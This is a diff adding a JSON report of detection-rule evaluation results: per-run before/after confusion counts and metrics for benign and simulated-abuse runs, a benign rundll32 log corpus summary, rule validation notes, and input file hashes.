+            "outcome": "TN",
+            "alerted": false,
+            "rule_ids": []
+          }
+        ]
+      },
+      "after": {
+        "counts": {
+          "TP": 0,
+          "FP": 0,
+          "TN": 1,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": null,
+          "recall": null,
+          "f1": null,
+          "fpr": 0.0
+        },
+        "runs": [
+          {
+            "run_id": "B04-01",
+            "label": "benign",
+            "outcome": "TN",
+            "alerted": false,
+            "rule_ids": []
+          }
+        ]
+      },
+      "changed": false
+    },
+    {
+      "run_id": "M01-01",
+      "before": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "M01-01",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "M1"
+            ]
+          }
+        ]
+      },
+      "after": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "M01-01",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "M1"
+            ]
+          }
+        ]
+      },
+      "changed": false
+    },
+    {
+      "run_id": "M01-02",
+      "before": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "M01-02",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "M1"
+            ]
+          }
+        ]
+      },
+      "after": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "M01-02",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "M1"
+            ]
+          }
+        ]
+      },
+      "changed": false
+    },
+    {
+      "run_id": "M01-03",
+      "before": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "M01-03",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "M1"
+            ]
+          }
+        ]
+      },
+      "after": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "M01-03",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "M1"
+            ]
+          }
+        ]
+      },
+      "changed": false
+    },
+    {
+      "run_id": "M02-03",
+      "before": {
+        "counts": {
+          "TP": 0,
+          "FP": 0,
+          "TN": 0,
+          "FN": 1
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": null,
+          "recall": 0.0,
+          "f1": 0.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "M02-03",
+            "label": "simulated_abuse",
+            "outcome": "FN",
+            "alerted": false,
+            "rule_ids": []
+          }
+        ]
+      },
+      "after": {
+        "counts": {
+          "TP": 0,
+          "FP": 0,
+          "TN": 0,
+          "FN": 1
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": null,
+          "recall": 0.0,
+          "f1": 0.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "M02-03",
+            "label": "simulated_abuse",
+            "outcome": "FN",
+            "alerted": false,
+            "rule_ids": []
+          }
+        ]
+      },
+      "changed": false
+    },
+    {
+      "run_id": "M02-04",
+      "before": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "M02-04",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "M2"
+            ]
+          }
+        ]
+      },
+      "after": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "M02-04",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "M2"
+            ]
+          }
+        ]
+      },
+      "changed": false
+    },
+    {
+      "run_id": "R01-01",
+      "before": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "R01-01",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "R1"
+            ]
+          }
+        ]
+      },
+      "after": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "R01-01",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "R1"
+            ]
+          }
+        ]
+      },
+      "changed": false
+    },
+    {
+      "run_id": "R01-02",
+      "before": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "R01-02",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "R1"
+            ]
+          }
+        ]
+      },
+      "after": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "R01-02",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "R1"
+            ]
+          }
+        ]
+      },
+      "changed": false
+    },
+    {
+      "run_id": "R01-03",
+      "before": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "R01-03",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "R1"
+            ]
+          }
+        ]
+      },
+      "after": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "R01-03",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "R1"
+            ]
+          }
+        ]
+      },
+      "changed": false
+    }
+  ],
+  "public_benign": [
+    {
+      "file": "nextron_win10-client.jsonl",
+      "events": 6,
+      "process_records": 6,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "nextron_win11-client-2023.jsonl",
+      "events": 68,
+      "process_records": 68,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "nextron_win11-client.jsonl",
+      "events": 9,
+      "process_records": 8,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "nextron_win2022-ad.jsonl",
+      "events": 4,
+      "process_records": 4,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "nextron_win2022-azure.jsonl",
+      "events": 5,
+      "process_records": 5,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "nextron_win2022-standalone.jsonl",
+      "events": 2,
+      "process_records": 2,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "nextron_win7-x86.jsonl",
+      "events": 1,
+      "process_records": 1,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host1_bestpractice_it01.jsonl",
+      "events": 24,
+      "process_records": 23,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host1_bestpractice_it02.jsonl",
+      "events": 53,
+      "process_records": 53,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host1_bestpractice_it03.jsonl",
+      "events": 22,
+      "process_records": 22,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host1_bestpractice_it04.jsonl",
+      "events": 23,
+      "process_records": 23,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host1_bestpractice_it05.jsonl",
+      "events": 22,
+      "process_records": 22,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host1_bestpractice_it06.jsonl",
+      "events": 54,
+      "process_records": 54,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host1_bestpractice_it07.jsonl",
+      "events": 23,
+      "process_records": 23,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host1_bestpractice_it08.jsonl",
+      "events": 45,
+      "process_records": 45,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host1_bestpractice_it09.jsonl",
+      "events": 59,
+      "process_records": 56,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host1_bestpractice_it10.jsonl",
+      "events": 69,
+      "process_records": 66,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host2_bestpractice_it01.jsonl",
+      "events": 96,
+      "process_records": 93,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host2_bestpractice_it02.jsonl",
+      "events": 87,
+      "process_records": 84,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host2_bestpractice_it03.jsonl",
+      "events": 92,
+      "process_records": 89,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host2_bestpractice_it04.jsonl",
+      "events": 95,
+      "process_records": 92,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host2_bestpractice_it05.jsonl",
+      "events": 93,
+      "process_records": 90,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host2_bestpractice_it06.jsonl",
+      "events": 64,
+      "process_records": 64,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host2_bestpractice_it07.jsonl",
+      "events": 69,
+      "process_records": 69,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host2_bestpractice_it08.jsonl",
+      "events": 71,
+      "process_records": 71,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host2_bestpractice_it09.jsonl",
+      "events": 63,
+      "process_records": 63,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    },
+    {
+      "file": "socbed_host2_bestpractice_it10.jsonl",
+      "events": 70,
+      "process_records": 70,
+      "eligible_handler_pairs": {
+        "R6": 0,
+        "R5": 0,
+        "R4": 0,
+        "R7": 0
+      },
+      "new_alerted_processes": []
+    }
+  ],
+  "changed_historical_runs": [],
+  "public_benign_summary": {
+    "files": 27,
+    "events": 1289,
+    "process_records": 1266,
+    "new_alerted_processes": 0,
+    "eligible_handler_pairs": {
+      "R4": 0,
+      "R5": 0,
+      "R6": 0,
+      "R7": 0
+    },
+    "limitation": "Source-labelled public corpus; duplicates, missing fields and same-API representation limit FPR inference."
+  },
+  "yaml_validation": {
+    "files_parsed": 8,
+    "unique_uuids": true,
+    "selector_cases": 1313,
+    "limitation": "Restricted normalized-selector harness, not Sigma conversion/backend execution."
+  },
+  "input_hashes": {
+    "reports/runs/ART-M10/ART-M10-journal.jsonl": "abcfe0fe04ca0330aee68d7e53970ef4c79cc5edb4a9f55c191dc093436881d3",
+    "raw/runs/ART-M10/ART-M10-sysmon.jsonl": "3dd08c8784b28520fc7509d05400c1cccf48aaa4a12a65a3e30d18bec617d40d",
+    "reports/runs/ART-R02/ART-R02-journal.jsonl": "53943e53ca75a11860f7d77e65cf720df6df969b0bc042d316e72a0f75257b3c",
+    "raw/runs/ART-R02/ART-R02-sysmon.jsonl": "2b4f4499853f34ba35a000155e0fcb9dd867f27752b726790acd2cb624cf6010",
+    "reports/runs/ART-R03/ART-R03-journal.jsonl": "21f545de8792e750009c4aa8e706277aca463d2305a361d8fb567efe09a0ab6f",
+    "raw/runs/ART-R03/ART-R03-sysmon.jsonl": "1673a93d21eb169712f84f7250dc3c53b3214b55ed7f231d688964584f54f7c5",
+    "reports/runs/ART-R09/ART-R09-journal.jsonl": "7fa386353ab671736d2705b0210dee6491307dde6b416ef81f309d8e80560e63",
+    "raw/runs/ART-R09/ART-R09-sysmon.jsonl": "7f99c5c1192775df320e23f9b22e0d5c70473269c88eed469277a17665eb1fd3",
+    "reports/runs/B02-01/B02-01-journal.jsonl": "4c5cf8289c01ce4af216dfe91128193d2f8b669b4c01e9be3218dac8a3666f34",
+    "raw/runs/B02-01/B02-01-sysmon.jsonl": "5515179110a5156e519497ecb407d9dba1c3537909ab7a09eef031ffbb76455c",
+    "reports/runs/B02-02/B02-02-journal.jsonl": "33776c4dd9ac2ff006ce57d6560ffd2002f4e44499f6580b80737cf7f15e1c53",
+    "raw/runs/B02-02/B02-02-sysmon.jsonl": "ba4f093f3e03fc485b59e79274ffbf65f5a58638a28208437a6947a7db84e307",
+    "reports/runs/B02-03/B02-03-journal.jsonl": "c5706ba70f5e3527bcda299aebe2979d0d09bae68d96e320d746f86a7d5646fd",
+    "raw/runs/B02-03/B02-03-sysmon.jsonl": "5a4bae59ba346b2fa4c3fec33a77b93fe0986a56f7e25184df707604de53363a",
+    "reports/runs/B03-01/B03-01-journal.jsonl": "5a50d1548ac1e85828ff95a1038924d8da07264990c890ff255afbfe7cc1cac0",
+    "raw/runs/B03-01/B03-01-sysmon.jsonl": "b1e9a08933e20b2a972d5e612151fa49e92037a643301152cc75048b0be81005",
+    "reports/runs/B04-01/B04-01-journal.jsonl": "2b945087f048f01a1e2ef575f61ce585cd4ec6564a9239061b72990a9caa3f90",
+    "raw/runs/B04-01/B04-01-sysmon.jsonl": "38567dd14a97087a5974f4c2223fc9472cbcefffd3d9f5881172f4d94616f4ce",
+    "reports/runs/M01-01/M01-01-journal.jsonl": "6e8157f2d02dfc73da346b8c31388541a4ca0355f5b8d543dc00e607ef09bdf6",
+    "raw/runs/M01-01/M01-01-sysmon.jsonl": "2c539271d82bd9ac2339077344826ec317e4ca9a779a3dc417538cc78907b4b8",
+    "reports/runs/M01-02/M01-02-journal.jsonl": "fce2f368fd8c4086dea9e6181047de9692cb74348a7348221e074becf5981667",
+    "raw/runs/M01-02/M01-02-sysmon.jsonl": "0204af099adfdf74a029340f7628b36dfb601de3491cde039d6ea173024f6fb2",
+    "reports/runs/M01-03/M01-03-journal.jsonl": "0e9c40fe27b8eef2b98cd37ca29a207dd39edd9125785038fcc723de40570623",
+    "raw/runs/M01-03/M01-03-sysmon.jsonl": "85c78bcc80291c6e09df3f13d73fe8fc1d3fe506b553b1e0c764422aa408f27c",
+    "reports/runs/M02-03/M02-03-journal.jsonl": "48f68581d62aaee59fd1f773fab0936a4aaef061ede0e029390205285ecc68b2",
+    "raw/runs/M02-03/M02-03-sysmon.jsonl": "efe40acfc59f5d7d1bfca0d42cf4ab41cd298254bee29cc00da0b624a7a9ed87",
+    "reports/runs/M02-04/M02-04-journal.jsonl": "9169de3049fca5db5b2fde1aa0130c60bac69909f6be968041b27e3fff459d35",
+    "raw/runs/M02-04/M02-04-sysmon.jsonl": "f5588e1180d55e8ae61b0e5345a2ae8797e5a1f4fd704498f81c09062d243923",
+    "reports/runs/R01-01/R01-01-journal.jsonl": "e5e16385f78efc8247e4d10607671d66c2f9c7081b6e13eec1bedaac19085cc6",
+    "raw/runs/R01-01/R01-01-sysmon.jsonl": "9327fde816a634f68a1e1b46e46a4b88bf82bf3b09fa485d4cde1f37e58bea5e",
+    "reports/runs/R01-02/R01-02-journal.jsonl": "816f057b5a430ea254170a2bc444b715b54ce78b6aecf84d3ccd0bac0fa99573",
+    "raw/runs/R01-02/R01-02-sysmon.jsonl": "652d82d79c693d4e67ff76088dd9d9c8b25b3fb846888a212919a1fa3fd9ad1e",
+    "reports/runs/R01-03/R01-03-journal.jsonl": "022decab6cd01ab2ff9aa3c9b0d68fda0b4119908cb13ba70b4460d96526a731",
+    "raw/runs/R01-03/R01-03-sysmon.jsonl": "52e3a6242fb9cd9be1e2aee451da08bbcd1e114f04f510d5718269bb086dce75",
+    "dataset_benign_rundll32/logs/nextron_win10-client.jsonl": "db57a1c6a7160dd26f4d07fcabf5262477a5ce5a8eadb60b1b190fd5fdfe34c6",
+    "dataset_benign_rundll32/logs/nextron_win11-client-2023.jsonl": "3d690851f2e865ae0577f189f80fbfe1179e697734328645dda95be482b9050b",
+    "dataset_benign_rundll32/logs/nextron_win11-client.jsonl": "a9fcc0c98200e080435d6e3fa575d091563c9e69cc9a5a7b7806b7562e7e8f14",
+    "dataset_benign_rundll32/logs/nextron_win2022-ad.jsonl": "8705329312f314784b4baa18b7931c30ec6096500cb164c906c06d271d20edb8",
+    "dataset_benign_rundll32/logs/nextron_win2022-azure.jsonl": "02e1185492eb5d21823ba0381734b40cc45b045512a81972b41ddf213e0578c8",
+    "dataset_benign_rundll32/logs/nextron_win2022-standalone.jsonl": "dbb8388beccb5ea519713db1b189012c2f7fcd03ba927d0aa60223d9028ee384",
+    "dataset_benign_rundll32/logs/nextron_win7-x86.jsonl": "250d45bee5e29a4175906d176b7962b05cb7a1550a162d4181c392d0d31c9042",
+    "dataset_benign_rundll32/logs/socbed_host1_bestpractice_it01.jsonl": "5fef9211700d62b96f45796aacb164d2896986037f74ee991754299728b9e838",
+    "dataset_benign_rundll32/logs/socbed_host1_bestpractice_it02.jsonl": "73667042976ee8637bb3346559da0fc380c4b71efa1a421a1f6619ef8fda3e30",
+    "dataset_benign_rundll32/logs/socbed_host1_bestpractice_it03.jsonl": "13cfe689639ae1749dbd3b7ca893b06b927b6d8a4869d0939f158ec2e7997739",
+    "dataset_benign_rundll32/logs/socbed_host1_bestpractice_it04.jsonl": "7a47d63edaac9adaa49822d5d3352840f3d681b6ad7b5465c15dbc7724d7b40c",
+    "dataset_benign_rundll32/logs/socbed_host1_bestpractice_it05.jsonl": "405b7978f38f7de2dae4308b090900c51a9c23978b9a1d58805707fde9a4fd7b",
+    "dataset_benign_rundll32/logs/socbed_host1_bestpractice_it06.jsonl": "0ebe5bce4503efb96f44a72b0cafb45a040687e61d143f4755df0c76dc634ed6",
+    "dataset_benign_rundll32/logs/socbed_host1_bestpractice_it07.jsonl": "61d2357bf86d64d966acb3a9d6aec5458ea08f6609a1e0ce0570c5b52c776879",
+    "dataset_benign_rundll32/logs/socbed_host1_bestpractice_it08.jsonl": "8a63ba00f67b5124da43cfbcd52529b863d9330bc854687d8f5d4f97347da30f",
+    "dataset_benign_rundll32/logs/socbed_host1_bestpractice_it09.jsonl": "16d4bd4796760ca2d741de7b0350b52cc73a3a9fb5e0ad261df43446395781e2",
+    "dataset_benign_rundll32/logs/socbed_host1_bestpractice_it10.jsonl": "78de26e37bee2439ebf30975e1750eb46715841c7330ff870ff52d7ad408e3c9",
+    "dataset_benign_rundll32/logs/socbed_host2_bestpractice_it01.jsonl": "958ae91dd019e0afc81f1320ca6c3caf5f6a45c6567b66eedd560b9f97a3a6a5",
+    "dataset_benign_rundll32/logs/socbed_host2_bestpractice_it02.jsonl": "83ea819e9704a9d3ff87cc81546fb5da48ffbd3c267ab53095017e48d86c6808",
+    "dataset_benign_rundll32/logs/socbed_host2_bestpractice_it03.jsonl": "13309ecc5bd09b6a9e2144376e23902ad10c0384abd8e16df95093e9b6d09b18",
+    "dataset_benign_rundll32/logs/socbed_host2_bestpractice_it04.jsonl": "90483a13f48313465590ab93842dd41a1155d500f88cde911bedff0b8547f567",
+    "dataset_benign_rundll32/logs/socbed_host2_bestpractice_it05.jsonl": "44d0360872753d532598368b64f76ef49acc7928c73544c871620848c9473f51",
+    "dataset_benign_rundll32/logs/socbed_host2_bestpractice_it06.jsonl": "1fb1b574b7ccef9da36f3e55fa4abad9c08b8925817854e1cc8af8023b5d899f",
+    "dataset_benign_rundll32/logs/socbed_host2_bestpractice_it07.jsonl": "2b119b48146b2d8f7b691f8080ff0a1290d8fbd42fc8528ab1637be123963339",
+    "dataset_benign_rundll32/logs/socbed_host2_bestpractice_it08.jsonl": "ff67f76332b090235b1acb994aea8304b7dd3c0ffe475d0de435175802f2471b",
+    "dataset_benign_rundll32/logs/socbed_host2_bestpractice_it09.jsonl": "bfb9ca4dc0c6f187c2d3c20c81749276df866d7df087a48a9b0b0f40fb17d114",
+    "dataset_benign_rundll32/logs/socbed_host2_bestpractice_it10.jsonl": "120ba78f2b83bb18e43e1ed86f446e1827e6b943dd646538cacec89de4e7f6d6"
+  }
+}
